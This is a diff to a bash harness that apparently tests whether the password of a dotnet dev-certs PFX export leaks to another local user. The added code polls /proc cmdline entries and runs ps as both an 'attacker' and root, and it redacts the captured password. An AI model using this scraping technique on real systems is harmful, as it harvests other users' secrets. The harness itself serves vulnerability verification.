@@ -46,6 +46,17 @@ DLL="$DOTNET_ROOT/sdk/$SDK/Microsoft.AspNetCore.DeveloperCertificates.XPlat.dll"
 log "START|utc=$(date -u +%FT%TZ)|sdk=$SDK"
 log "ENV|os=$(grep -m1 '^PRETTY_NAME=' /etc/os-release 2>/dev/null || true)|kernel=$(uname -sr)|nproc=$(nproc)"
 log "SERVED|dll=$DLL|dll_sha256=$(sha256sum "$DLL" | cut -d' ' -f1)"
+TOOL="$(find "$DOTNET_ROOT/sdk/$SDK" -type f -name dotnet-dev-certs 2>/dev/null | head -1 || true)"
+if [ -n "$TOOL" ]; then
+  log "SERVED_TOOL|path=$TOOL|sha256=$(sha256sum "$TOOL" | cut -d' ' -f1)"
+  TOOLDIR="$(dirname "$TOOL")"
+  for lib in "$TOOLDIR"/libaspnetcoretools.*; do
+    [ -f "$lib" ] || continue
+    log "SERVED_TOOL|lib=$lib|sha256=$(sha256sum "$lib" | cut -d' ' -f1)"
+  done
+else
+  log "SERVED_TOOL|notfound"
+fi
 "$DOTNET_ROOT/dotnet" --version | sed 's/^/E222|DOTNET_VERSION|/'
 "$DOTNET_ROOT/dotnet" --list-runtimes | grep -E 'NETCore.App|AspNetCore.App' | sed 's/^/E222|RUNTIME|/'
 
@@ -251,6 +262,15 @@ run_attacker procscan "$CAPFILE" 15 > "$WRAP/procscan.log" 2>&1 &
 SCANPID=$!
 run_attacker procdebug "$BASE/attacker/pfx/proc-seen.txt" 12 >/dev/null 2>&1 &
 DBGPID=$!
+ROOTSEEN="$WRAP/pfx-root-seen.txt"; : > "$ROOTSEEN"
+( for _ in $(seq 1 40); do
+    for p in /proc/[0-9]*/cmdline; do
+      c="$(tr '\0' ' ' < "$p" 2>/dev/null)" || continue
+      case "$c" in *dev-certs*) printf '%s\n' "$c" >> "$ROOTSEEN" ;; esac
+    done
+    sleep 0.15
+  done ) &
+ROOTWATCH=$!
 sleep 0.20
 run_victim "$VICTIM_TMPFS" --export-path "$BASE/share-pfx/cert.pfx" -p "$PFXPASS" > "$WRAP/armF.log" 2>&1 &
 VJOB=$!
@@ -258,6 +278,10 @@ rm -f "$BASE"/attacker/pfx/watch-*.txt
 for j in 1 2 3 4 5 6 7 8; do
   sleep 0.35
   run_attacker procwatch "$BASE/attacker/pfx/watch-$j.txt" >/dev/null 2>&1 || true
+  if [ "$j" = "3" ]; then
+    run_attacker_cmd "ps -u $VUSER -o pid,ppid,args" > "$WRAP/pfx-ps-attacker.txt" 2>&1 || true
+    ps -u "$VUSER" -o pid,ppid,args > "$WRAP/pfx-ps-root.txt" 2>&1 || true
+  fi
 done
 wait "$VJOB"
 VRC=$?
@@ -266,7 +290,18 @@ kill "$SCANPID" 2>/dev/null || true
 wait "$SCANPID" 2>/dev/null || true
 kill "$DBGPID" 2>/dev/null || true
 wait "$DBGPID" 2>/dev/null || true
+kill "$ROOTWATCH" 2>/dev/null || true
+wait "$ROOTWATCH" 2>/dev/null || true
 echo "E222|ARM_F|PROCSCAN_LOG=$(tail -1 "$WRAP/procscan.log" 2>/dev/null | tr -d '\r')"
+if [ -f "$ROOTSEEN" ]; then
+  sort -u "$ROOTSEEN" | sed -e "s/$PFXPASS/<SYNTHETIC-PW>/g" | head -20 | sed 's/^/E222|ARM_F|ROOT_SEEN|/'
+fi
+if [ -f "$WRAP/pfx-ps-attacker.txt" ]; then
+  sed -e "s/$PFXPASS/<SYNTHETIC-PW>/g" "$WRAP/pfx-ps-attacker.txt" | head -20 | sed 's/^/E222|ARM_F|PS_ATTACKER|/'
+fi
+if [ -f "$WRAP/pfx-ps-root.txt" ]; then
+  sed -e "s/$PFXPASS/<SYNTHETIC-PW>/g" "$WRAP/pfx-ps-root.txt" | head -20 | sed 's/^/E222|ARM_F|PS_ROOT|/'
+fi
 if [ -f "$BASE/attacker/pfx/proc-seen.txt" ]; then
   sort -u "$BASE/attacker/pfx/proc-seen.txt" | sed -e "s/$PFXPASS/<SYNTHETIC-PW>/g" | head -20 | sed 's/^/E222|ARM_F|PROC_SEEN|/'
 else
